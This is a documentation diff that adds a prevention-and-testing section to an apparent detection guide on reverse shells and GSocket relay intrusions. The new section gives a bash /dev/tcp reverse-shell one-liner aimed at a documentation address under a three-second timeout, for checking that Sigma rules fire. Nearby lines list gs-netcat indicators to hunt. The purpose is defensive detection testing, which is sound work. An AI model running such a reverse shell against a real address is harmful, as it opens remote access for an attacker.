@@ -216,6 +216,18 @@ The first thing most operators do with a raw shell is upgrade it to a TTY, so `s
 
 Relay tools take the attacker's address out of the picture. Microsoft's November 2026 write-up on GSocket describes web server intrusions where `gs-netcat` and the operator both connect outbound to the public Global Socket relay network. In Microsoft's words, there is "no threat actor-owned IP address or domain to block". The shell's parent is `gs-netcat`, which holds the relay connection, so expect the network rule above to stay quiet. Hunt for `gs-netcat` process names, staging under `/dev/shm/.gs-`, and connections to `gsocket.io`. Add `/gs-netcat` to `selection_interactive_parent` once you know the binary names on your hosts.
 
+## Prevention and testing
+
+Most servers have a short list of addresses they need to reach. Allow those and drop the rest of the outbound traffic, and a reverse shell has nowhere to connect. The [egress page](/docs/deeper/egress) covers the system tools that still reach out.
+
+To test, send a shell to an address with no host behind it. `timeout` ends it after three seconds.
+
+```bash
+timeout 3 bash -c 'bash -i >& /dev/tcp/192.0.2.10/4444 0>&1'
+```
+
+The process rule should alert on the `/dev/tcp/` command line. The network rule alerts too if your sensor records attempts as well as completed connections.
+
 ## Sigma rules on GitHub
 
 | Rule | Repository | Covers |
